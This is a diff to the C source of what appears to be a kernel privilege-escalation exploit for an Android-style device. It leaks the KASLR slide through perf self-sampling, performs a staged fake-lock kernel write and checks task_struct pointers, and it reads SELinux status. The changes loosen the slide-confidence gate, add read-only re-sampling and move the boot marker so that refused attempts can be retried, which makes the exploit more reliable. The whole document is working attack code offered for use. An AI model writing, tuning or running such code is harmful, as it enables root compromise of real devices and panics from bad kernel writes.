@@ -578,6 +578,10 @@ static int collect(struct prec *out, int max, int mode)
 }
 
 static int leak_slide(void)
+/* Last sample's separation, published for the adaptive wrapper. */
+static int g_slide_best, g_slide_second;
+
+static int leak_slide(void)
 {
     /* Measured with this exact PERF_COUNT_SW_CPU_CLOCK self-sampler on the
      * target munch boot (raw ip-base minus the verified true 2 MiB slide). */
@@ -628,15 +632,15 @@ static int leak_slide(void)
         else if (score[k] > second) second = score[k];
     }
     free(rs);
-    /* Fail closed on an ambiguous slide. The old 2x floor let boot
-     * 326d8085-3bcc-46ba-8ca4-690a205fb6ad through with
-     * anchor_hits=3390 / runner_up=1175 (2.88x); the wrong slide sent the
-     * stage-1 fake-lock write at unmapped memory and panicked the kernel.
-     * Boots that completed measured 11.5x and 5.7x separation, so require 4x
-     * and mark the durable trace so the controller can surface it. */
-    if (best < 8 || (second > 0 && best < second * 4)) {
+    /* Hard floor only: below 3x the sample is unusable and is refused here.
+     * 3x-5x is handed to leak_slide_adaptive(), which re-samples read-only
+     * before any kernel write. Measured: 2.88x panicked under the old 2x
+     * floor, 3.1x was refused by a fixed 4x floor, 5.7x and 11.5x completed. */
+    g_slide_best = best;
+    g_slide_second = second;
+    if (best < 8 || (second > 0 && best < second * 3)) {
         mark("w-anchor-weak-fail-closed");
-        printf("[!] slide rejected (best=%d second=%d of %d samples, need 4x)\n",
+        printf("[!] slide rejected (best=%d second=%d of %d samples, hard floor 3x)\n",
                best, second, n);
         return 0;
     }
@@ -644,6 +648,37 @@ static int leak_slide(void)
     printf("[+] kaslr slide=0x%llx text=0x%llx anchor_hits=%d runner_up=%d samples=%d\n",
            (unsigned long long)bs, (unsigned long long)g_text, best, second, n);
     return 1;
+}
+
+/* Adaptive anchor gate: one sample is trusted at >=5x separation. A 3x-5x
+ * sample is re-sampled read-only (no kernel write, no boot marker) up to two
+ * more times and must reach 4x before the write stage is allowed. This keeps
+ * the panic case (2.88x) refused while no longer discarding usable 3x boots. */
+static int leak_slide_adaptive(void)
+{
+    int attempt;
+    for (attempt = 1; attempt <= 3; attempt++) {
+        double ratio;
+        if (!leak_slide()) return 0;
+        ratio = g_slide_second > 0 ? (double)g_slide_best / (double)g_slide_second : 100.0;
+        if (g_slide_best >= 2000 && ratio >= 5.0) {
+            if (attempt > 1)
+                printf("[+] anchor accepted on re-sample %d (%.2fx best=%d second=%d)\n",
+                       attempt, ratio, g_slide_best, g_slide_second);
+            return 1;
+        }
+        if (attempt > 1 && g_slide_best >= 2000 && ratio >= 4.0) {
+            printf("[+] anchor accepted on re-sample %d (%.2fx best=%d second=%d)\n",
+                   attempt, ratio, g_slide_best, g_slide_second);
+            return 1;
+        }
+        printf("[~] anchor marginal on attempt %d (best=%d second=%d %.2fx) - re-sampling\n",
+               attempt, g_slide_best, g_slide_second, ratio);
+    }
+    mark("w-anchor-resample-disagree");
+    printf("[!] anchor re-sample never converged (last best=%d second=%d) - refusing before any write\n",
+           g_slide_best, g_slide_second);
+    return 0;
 }
 
 /* A real task_struct lives in the SLAB, i.e. inside the linear map, never in
@@ -1463,11 +1498,6 @@ static int orchestrator_auto(const char *self)
         printf("[auto] this boot already ran a stage - reboot before retrying\n");
         mark("auto-refuse-dirty-boot"); return 15;
     }
-    {
-        int m = open(marker, O_WRONLY | O_CREAT | O_TRUNC, 0644);
-        if (m < 0) { mark("auto-refuse-marker"); return 16; }
-        write(m, boot, strlen(boot)); write(m, "\n", 1); fsync(m); close(m);
-    }
     printf("[auto] kernel=%s uid=%d boot=%s\n", u.release, (int)getuid(), boot);
     mark("auto-preflight-ok");
 
@@ -1475,6 +1505,15 @@ static int orchestrator_auto(const char *self)
     if (rc != 3 && rc != 0) {
         printf("[auto] stage1 child failed rc=%d\n", rc);
         mark("auto-stage1-failed"); return 20;
+    }
+    /* Commit the this-boot marker only after a stage actually wrote to the
+     * kernel. A fail-closed refusal (weak anchor, weak W stack, ENOMEM) now
+     * leaves the boot retryable instead of burning a full reboot cycle. */
+    {
+        int m = open(marker, O_WRONLY | O_CREAT | O_TRUNC, 0644);
+        if (m < 0) { mark("auto-marker-write-failed"); return 16; }
+        write(m, boot, strlen(boot)); write(m, "\n", 1); fsync(m); close(m);
+        mark("auto-boot-marker-committed");
     }
     efd = open("/sys/fs/selinux/enforce", O_RDONLY);
     n = efd >= 0 ? read(efd, buf, 1) : -1;
@@ -1573,7 +1612,7 @@ int main(int argc, char **argv)
     if (g_sock < 0) { perror("socket"); return 1; }
 
     mark("leak-start");
-    if (!leak_slide()) return 1;
+    if (!leak_slide_adaptive()) return 1;
     /* Only v2 (__schedule x25 with post-load x20==x25 agreement) is allowed.
      * The inherited v1 reads el0_svc_common's pt_regs pointer from x19 on
      * munch, which is a canonical vmap address and would pass is_task_ptr(),
